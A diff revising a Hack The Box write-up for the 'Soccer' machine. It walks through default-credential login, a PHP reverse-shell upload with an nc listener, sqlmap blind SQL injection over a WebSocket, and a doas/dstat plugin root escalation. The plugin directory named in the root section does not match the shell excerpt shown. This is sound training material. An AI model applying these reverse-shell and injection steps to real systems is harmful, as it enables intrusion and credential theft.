@@ -1,26 +1,26 @@
-# SOCCER
+# Soccer
 
-[Machine link](https://app.hackthebox.com/machines/OpenAdmin)
+[Machine link](https://app.hackthebox.com/machines/Soccer)
 
 ![Machine Badge](https://img.shields.io/badge/Machine-Soccer-green)
 ![OS](https://img.shields.io/badge/OS-Linux-orange)
 ![Difficulty](https://img.shields.io/badge/Difficulty-Easy-yellow)
 
-| Property         | Value                                                                                                        |
-| ---------------- | ------------------------------------------------------------------------------------------------------------ |
-| **OS**           | Linux                                                                                                        |
-| **Difficulty**   | Easy                                                                                                         |
-| **Release Date** | 2022-12-17                                                                                                   |
-| **Retire Date**  | 2023-06-10                                                                                                   |
-| **IP**           | `10.129.3.233`                                                                                               |
-| **Techniques**   | Directory fuzzing (`ffuf`), Tiny File Manager (`CVE-2021-45010`), Default Credential, SQL Injection, privesc |
-| **Tags**         | `#web` `#privesc` `#linux`                                                                                   |
+| Property         | Value                                                                                                                               |
+| ---------------- | ----------------------------------------------------------------------------------------------------------------------------------- |
+| **OS**           | Linux                                                                                                                               |
+| **Difficulty**   | Easy                                                                                                                                |
+| **Release Date** | 2022-12-17                                                                                                                          |
+| **Retire Date**  | 2023-06-10                                                                                                                          |
+| **IP**           | `10.129.3.233`                                                                                                                      |
+| **Techniques**   | Directory fuzzing (`ffuf`), Default credentials, Tiny File Manager RCE (`CVE-2021-45010`), WebSocket blind SQLi (`sqlmap`), `doas` + `dstat` custom Python plugin privesc |
+| **Tags**         | `#web` `#sqli` `#websocket` `#privesc` `#linux`                                                                                     |
 
 ---
 
 ## Summary
 
-Soccer is an easy difficulty Linux machine that features a foothold based on default credentials, forfeiting access to a vulnerable version of the `Tiny File Manager`, which in turn leads to a reverse shell on the target system `(CVE-2021-45010)`. Enumerating the target reveals a subdomain which is vulnerable to a blind SQL injection through websockets. Leveraging the SQLi leads to dumped `SSH` credentials for the `player` user, who can run `dstat` using doas- an alternative to `sudo`. By creating a custom `Python` plugin for `doas`, a shell as `root` is then spawned through the `SUID` bit of the `doas` binary, leading to fully escalated privileges.
+**Soccer** is an easy Linux machine featuring a foothold via default credentials on an unlinked instance of **Tiny File Manager** (`2.4.3`), which is vulnerable to authenticated remote code execution (`CVE-2021-45010`). Enumerating the nginx configuration reveals an internal virtual host (`soc-player.soccer.htb`) backed by a WebSocket endpoint on port `9091` that is vulnerable to blind SQL injection. Dumping the `soccer_db` database with `sqlmap` leaks SSH credentials for `player`. Finally, `player` can run `/usr/bin/dstat` as root without a password via `doas`, allowing privilege escalation by dropping a custom Python plugin into the writable `/usr/local/share/dstat` directory.
 
 ---
 
@@ -86,19 +86,19 @@ PORT     STATE SERVICE         VERSION
 |_    </html>
 ```
 
-On enterering the IP into our browser, it returns the domain, we then add it to our `/etc/hosts` file
+On entering the IP into our browser, it redirects to `soccer.htb`, so we add it to `/etc/hosts`:
 
 ```bash
 echo "10.129.3.233 soccer.htb" | sudo tee -a /etc/hosts
 ```
 
-## Task 1
+### Task 1
 
 **What version of nginx is running on Soccer?**
 
 **ans:** `1.18.0`
 
-## Task 2
+### Task 2
 
 **What directory is hosting a file manager but not linked to anywhere on the site?**
 
@@ -128,35 +128,36 @@ ________________________________________________
 tiny                    [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 203ms]
 ```
 
-## Task 3
+**ans:** `/tiny`
+
+### Task 3
 
 **Find creds for the application and log in. What version of Tiny File Manager is running on Soccer?**
 
-I looked up the default credentials for `Tiny File Manager` on Google and it was `admin` and `admin@123`
+I looked up the default credentials for `Tiny File Manager` and found `admin` / `admin@123`.
 
 **ans:** `2.4.3`
 
-## Task 4
+### Task 4
 
 **What is the name of the directory on the file manager do you have write access to?**
 
-After signing in, `tiny > uploads` has the permissions `0757` with `others` being `read, write` and `execute`
+After signing in, `tiny > uploads` has permissions `0757`, giving `others` read, write, and execute access.
 
 **ans:** `uploads`
 
-## Task 5
+### Task 5
 
-**There is another virtual host configured nginx. What is the hostname?**
+**There is another virtual host configured in nginx. What is the hostname?**
 
-To find that, we'd need to obtain access to the server first. Looking up `Tiny File Manager` on Google we find a CVE for RCE `CVE-2021-45010`. We then upload a reverse shell `https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php` replacing the `ip` and `port` with ours then set up a listener
+To find that, we need access to the server first. Looking up `Tiny File Manager`, we find an RCE vulnerability (`CVE-2021-45010`). We upload a PHP reverse shell (`https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php`) with our IP and port, then set up a listener:
 
 ```bash
 nc -lvnp 4444
 listening on [any] 4444 ...
 ```
 
-Upload it, head back to the file manager, click on the file and click `open`
-We recieve a connection on our listener
+Upload it, head back to the file manager, click on the file, and click `open`. We receive a connection on our listener:
 
 ```console
 connect to [10.10.14.177] from (UNKNOWN) [10.129.3.233] 35394
@@ -218,27 +219,29 @@ server {
 }
 ```
 
-## Task 6
+**ans:** `soc-player.soccer.htb`
+
+### Task 6
 
 **On loading the /check page on the new site, what is the full URL of the connection made to port 9091?**
 
-Add the new site to your `/etc/hosts` file
+Add the new site to `/etc/hosts`:
 
 ```bash
 echo "10.129.3.233 soc-player.soccer.htb" | sudo tee -a /etc/hosts
 ```
 
-Visit `http://soc-player.soccer.htb/check` you'd be asked to login first, then vist `http://soc-player.soccer.htb/login` create an account and return back to `check`. View the page-source and you find the URL of the connection made to port `9091`
+Visit `http://soc-player.soccer.htb/check`—you are asked to log in first, so visit `http://soc-player.soccer.htb/login`, create an account, and return to `/check`. Viewing the page source reveals the WebSocket URL connecting to port `9091`.
 
 **ans:** `ws://soc-player.soccer.htb:9091`
 
-## Task 7
+### Task 7
 
 **What is the one non-default database found on the target?**
 
-When we input our ticket id into the input box, we get the remaining days for teh ticket. This same endpoint is vulnerable to sql injection
+When we enter our ticket ID into the input box, we get the remaining days for the ticket. This endpoint is vulnerable to SQL injection.
 
-Now we use sqlmap
+Now we use `sqlmap`:
 
 ```console
 sqlmap -u "ws://soc-player.soccer.htb:9091" --data '{"id": "*"}' --dbs --threads 10 --level 5 --risk 3 --batch
@@ -292,9 +295,9 @@ available databases [5]:
 
 **ans:** `soccer_db`
 
-## User Flag
+### Task 8: User Flag
 
-Now we dump the contents of the `soccer_db` database, there we find the username `player` and password
+Now we dump the contents of the `soccer_db` database, where we find the username `player` and password:
 
 ```console
 sqlmap -u "ws://soc-player.soccer.htb:9091" --data '{"id": "*"}' --threads 10 -D soccer_db --dump --batch
@@ -377,17 +380,17 @@ Table: accounts
 [*] ending @ 12:25:10 /2026-12-21/
 ```
 
-After we SSH into the victim server using the newly found credentials
+After we SSH into the victim server using the newly found credentials:
 
 ```bash
 ssh player@10.129.3.233
 player@soccer:~$ ls
 user.txt
 player@soccer:~$ cat user.txt
-8c0665895ca6adc703553ee1600a224b
+8c06…224b
 ```
 
-## Task 9
+### Task 9
 
 **Which binary that is similar to sudo is found on the target machine and has the SetUID bit set?**
 
@@ -401,11 +404,11 @@ player@soccer:~$ find / -perm -4000 -type f 2>/dev/null
 
 **ans:** `doas`
 
-## Task 10
+### Task 10
 
 **What command can the player user run as root with doas without a password?**
 
-We run the command `man /usr/local/bin/doas`, there we find the configuration file. Then we run `cat /usr/local/etc/doas.conf` which tells us:
+We run `man /usr/local/bin/doas` to locate its configuration file, then run `cat /usr/local/etc/doas.conf`, which shows:
 
 ```console
 permit nopass player as root cmd /usr/bin/dstat
@@ -413,17 +416,17 @@ permit nopass player as root cmd /usr/bin/dstat
 
 **ans:** `/usr/bin/dstat`
 
-## Task 11
+### Task 11
 
 **Which directory can be used to host plugins for dstat command when run as root and is writable by the player user?**
 
-We view the manual page for the command `dstat` and learn the plugins are in a directory in teh binary path
+Viewing the manual page for `dstat` shows that custom plugins can be loaded from a directory in the local share path:
 
 **ans:** `/usr/local/share/dstat`
 
-## Root Flag
+### Task 12: Root Flag
 
-Having SetUID on dstat we exploit by creating our own plugin and running it
+With `doas` allowing `player` to run `/usr/bin/dstat` as root without a password, we can escalate privileges by creating a custom plugin in `/usr/local/share/dstat` and invoking it:
 
 ```console
 player@soccer:/usr/share/doc/dstat$ cd /usr/share/dstat
@@ -484,5 +487,5 @@ root@soccer:/usr/share/dstat# cd /root
 root@soccer:~# ls
 app  root.txt  run.sql  snap
 root@soccer:~# cat root.txt
-3cebc0f97c2fe8fd0fbd4455dd4d26c5
+3ceb…26c5
 ```
